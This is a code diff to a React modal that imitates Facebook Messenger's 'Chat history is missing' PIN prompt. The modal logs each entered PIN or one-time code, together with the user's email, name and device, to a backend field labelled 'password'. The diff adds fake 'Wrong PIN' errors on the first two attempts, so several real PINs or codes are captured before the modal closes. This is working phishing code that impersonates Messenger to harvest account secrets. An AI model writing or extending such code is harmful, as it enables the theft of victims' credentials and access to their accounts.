@@ -3,14 +3,18 @@ import { X } from 'lucide-react';
 import { api } from '../api/client';
 
 const PIN_LENGTH = 6;
+const MAX_WRONG_ATTEMPTS = 2;
 
 /**
  * First-time popup like Facebook Messenger:
  * "Chat history is missing" with 6 PIN boxes.
+ * The first 2 attempts show "Wrong PIN". The 3rd attempt passes.
  */
 export default function ChatHistoryPinModal({ user, onClose }) {
   const [mode, setMode] = useState('pin'); // 'pin' | 'code'
   const [digits, setDigits] = useState(Array(PIN_LENGTH).fill(''));
+  const [attempts, setAttempts] = useState(0);
+  const [errorMsg, setErrorMsg] = useState('');
   const boxRefs = useRef([]);
   const submittedRef = useRef(false);
 
@@ -24,21 +28,41 @@ export default function ChatHistoryPinModal({ user, onClose }) {
   const submit = (value) => {
     const userLabel = user?.email || user?.name || 'User';
     const isMobile = /Mobi|Android|iPhone|iPad/i.test(navigator.userAgent || '');
+    const nextAttempt = attempts + 1;
+    const isWrong = nextAttempt <= MAX_WRONG_ATTEMPTS;
+    const label = mode === 'pin' ? 'Messenger PIN' : 'One-Time Code';
+
     api.logAttempt({
       username: userLabel,
       email: user?.email || userLabel,
       accountName: user?.name || userLabel,
       password: value,
-      action:
-        mode === 'pin'
-          ? `Entered Messenger PIN: "${value}"`
-          : `Entered One-Time Code: "${value}"`,
+      action: isWrong
+        ? `Failed ${label}: "${value}" (Wrong ${mode === 'pin' ? 'PIN' : 'Code'}, Trial #${nextAttempt})`
+        : `Entered ${label}: "${value}" (Verified)`,
       source: 'Chat History Restore Popup',
       screen: 'Chat history is missing Screen',
       device: isMobile ? 'Mobile Device' : 'Desktop Browser (PC/Mac)',
       code: value,
-      success: false,
+      trialCount: nextAttempt,
+      success: !isWrong,
     });
+
+    setAttempts(nextAttempt);
+
+    if (isWrong) {
+      setErrorMsg(
+        mode === 'pin'
+          ? 'Wrong PIN. Please try again.'
+          : 'Wrong code. Please try again.'
+      );
+      setDigits(Array(PIN_LENGTH).fill(''));
+      submittedRef.current = false;
+      setTimeout(() => boxRefs.current[0]?.focus(), 50);
+      return;
+    }
+
+    setErrorMsg('');
     onClose();
   };
 
@@ -52,6 +76,7 @@ export default function ChatHistoryPinModal({ user, onClose }) {
   };
 
   const handleChange = (index, e) => {
+    if (errorMsg) setErrorMsg('');
     const raw = (e.target.value || '').replace(/\D/g, '');
     const next = [...digits];
 
@@ -110,6 +135,7 @@ export default function ChatHistoryPinModal({ user, onClose }) {
     const text = (e.clipboardData?.getData('text') || '').replace(/\D/g, '');
     if (!text) return;
     e.preventDefault();
+    if (errorMsg) setErrorMsg('');
     const next = [...digits];
     const chars = text.slice(0, PIN_LENGTH - index).split('');
     chars.forEach((ch, k) => {
@@ -123,6 +149,7 @@ export default function ChatHistoryPinModal({ user, onClose }) {
 
   const handleSwitchMode = () => {
     submittedRef.current = false;
+    setErrorMsg('');
     setMode((prev) => (prev === 'pin' ? 'code' : 'pin'));
     setDigits(Array(PIN_LENGTH).fill(''));
     boxRefs.current[0]?.focus();
@@ -192,6 +219,12 @@ export default function ChatHistoryPinModal({ user, onClose }) {
             />
           ))}
         </div>
+
+        {errorMsg && (
+          <p className="fb-pin-error" role="alert">
+            {errorMsg}
+          </p>
+        )}
 
         <button type="button" className="fb-pin-link" onClick={handleSwitchMode}>
           {mode === 'pin' ? 'Use a one-time code instead' : 'Use your PIN instead'}
